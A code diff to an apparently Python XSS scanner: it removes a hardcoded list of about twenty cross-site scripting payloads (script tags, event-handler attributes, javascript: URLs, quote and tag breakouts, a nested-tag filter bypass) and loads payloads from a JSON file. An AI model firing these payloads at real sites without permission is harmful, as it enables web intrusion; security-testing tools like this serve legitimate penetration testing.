@@ -27,6 +27,10 @@ SYM_L = "!#%&^*()[]{}"
 SYM_R = "{}[]()*^&%#!"
 
 
+
+PAYLOADS = []
+
+
 def banner():
     width = 64
     art = [
@@ -50,29 +54,7 @@ def banner():
     print()
 
 
-PAYLOADS = [
-    ("script-tag", "<script>alert(1)</script>"),
-    ("script-dquote", '"><script>alert(1)</script>'),
-    ("script-squote", "'><script>alert(1)</script>"),
-    ("img-onerror", "<img src=x onerror=alert(1)>"),
-    ("img-onerror-dq", '"><img src=x onerror=alert(1)>'),
-    ("svg-onload", "<svg/onload=alert(1)>"),
-    ("svg-onload2", "<svg onload=alert(1)>"),
-    ("body-onload", "<body onload=alert(1)>"),
-    ("iframe-js", "<iframe src=javascript:alert(1)>"),
-    ("details-ontoggle", "<details open ontoggle=alert(1)>"),
-    ("a-javascript", '<a href="javascript:alert(1)">x</a>'),
-    ("math-mglyph", "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>"),
-    ("js-break-sq", "'-alert(1)-'"),
-    ("js-break-dq", '\\";alert(1);//'),
-    ("script-close", "</script><script>alert(1)</script>"),
-    ("script-nested", "<scr<script>ipt>alert(1)</script>"),
-    ("img-quoted", '<img src="x" onerror="alert(1)">'),
-    ("autofocus-input", '" autofocus onfocus="alert(1)'),
-    ("select-focus", '"><select onfocus=alert(1) autofocus>'),
-    ("video-source", '"><video><source onerror=alert(1)>'),
-    ("form-action", '"><form action=javascript:alert(1)><input type=submit>'),
-]
+
 
 DOM_SINKS = [
     "innerHTML", "outerHTML", "document.write", "insertAdjacentHTML",
@@ -315,12 +297,37 @@ def main():
     ap.add_argument("--verify", action="store_true", help="verify TLS (default off)")
     ap.add_argument("--user-agent",
                     default="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 NXSS/1.0")
+    ap.add_argument("-p", "--payloads", help="Input JSON file with payloads", metavar="FILE", default="payloads.json")
     args = ap.parse_args()
 
     if not args.url and not args.list:
         ap.print_help()
         sys.exit(1)
 
+    global PAYLOADS
+
+    file_path = args.payloads
+
+    try:
+        with open(file_path, "r", encoding="utf-8") as f:
+            raw_payloads = json.load(f)
+            if isinstance(raw_payloads, dict):
+                PAYLOADS = list(raw_payloads.items())
+            elif isinstance(raw_payloads, list):
+                PAYLOADS = [
+                    (item[0], item[1]) if isinstance(item, (list, tuple)) and len(item) >= 2
+                    else (f"p_{idx}", str(item))
+                    for idx, item in enumerate(raw_payloads)
+                ]
+            else:
+                print("Error: Unsupported JSON structure in payloads file.", file=sys.stderr)
+                sys.exit(1)
+    except FileNotFoundError:
+        print(f"Error: File '{file_path}' not found.", file=sys.stderr)
+        sys.exit(1)
+    except json.JSONDecodeError as e:
+        print(f"Error: Invalid JSON format in '{file_path}': {e}", file=sys.stderr)
+        sys.exit(1)
     sessions = SessionFactory(args)
 
     targets = []
